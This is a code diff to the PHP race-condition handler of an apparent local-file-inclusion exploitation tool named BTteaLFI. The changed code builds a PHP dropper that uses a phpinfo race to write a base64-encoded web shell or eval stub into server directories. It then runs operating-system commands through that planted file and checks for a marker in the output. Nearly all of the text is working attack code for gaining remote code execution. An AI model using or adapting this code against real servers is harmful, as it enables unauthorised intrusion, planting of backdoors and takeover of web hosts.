@@ -1,5 +1,5 @@
 # BTteaLFI
-# Copyright (C) 2024-2025 BTtea
+# Copyright (C) 2024-2027 BTtea
 #
 # This file is licensed under GPLv2. See LICENSE.txt for details.
 
@@ -70,13 +70,11 @@ class PhpinfoRaceHandler(BaseRceHandler):
                 shell_dirs.remove(tmp_dir)
                 shell_dirs.insert(0, tmp_dir)
 
-        for func_name in self._get_available_exec_funcs():
-            webshell_code = self._php_webshell(
-                self.prefix_marker, self.suffix_marker,
-                func_name, '$_SERVER["HTTP_X_C"]')
-            webshell_b64 = base64.b64encode(
-                webshell_code.encode()).decode()
+        webshell_code = self._eval_stub()
+        webshell_b64 = base64.b64encode(
+            webshell_code.encode()).decode()
 
+        for func_name in self._get_available_exec_funcs():
             setup_marker = random_string()
 
             for shell_dir in shell_dirs:
@@ -84,14 +82,15 @@ class PhpinfoRaceHandler(BaseRceHandler):
                     f'bttea_os_{random_string()}.php')
                 shell_path = f'{shell_dir}/{self._shell_name}'
                 self.logger.debug(
-                    f"writing webshell to {shell_path} via "
+                    f"writing eval stub to {shell_path} via "
                     f"phpinfo race ({func_name})")
 
+                marker_chr = self._php_chr(setup_marker)
                 dropper = (
                     f'<?php '
                     f'file_put_contents("{shell_path}",'
                     f'base64_decode("{webshell_b64}"));'
-                    f'echo "{setup_marker}";'
+                    f'echo {marker_chr};'
                     f'?>')
 
                 parsed = ParsedURL(cfg.phpinfo)
@@ -192,8 +191,10 @@ class PhpinfoRaceHandler(BaseRceHandler):
                 self._shell_real_path = shell_path
                 self._shell_path = self._lfi_path(shell_path)
                 test_marker = random_string()
-                output = self.execute(
-                    f'echo {test_marker}')
+                output = self._send_eval_lfi(
+                    self._shell_path,
+                    f'echo {test_marker}',
+                    func_name=func_name)
                 if output and test_marker in output:
                     self._exec_func = func_name
                     self.logger.info(
@@ -737,11 +738,4 @@ class PhpinfoRaceHandler(BaseRceHandler):
     def execute(self, cmd):
         if not self._shell_path:
             return None
-        resp = self._send_lfi(
-            self._shell_path,
-            extra_headers={'X-C': cmd})
-        if resp == 'Q':
-            return 'Q'
-        if resp is None:
-            return None
-        return self._extract_output(resp.body)
+        return self._send_eval_lfi(self._shell_path, cmd)
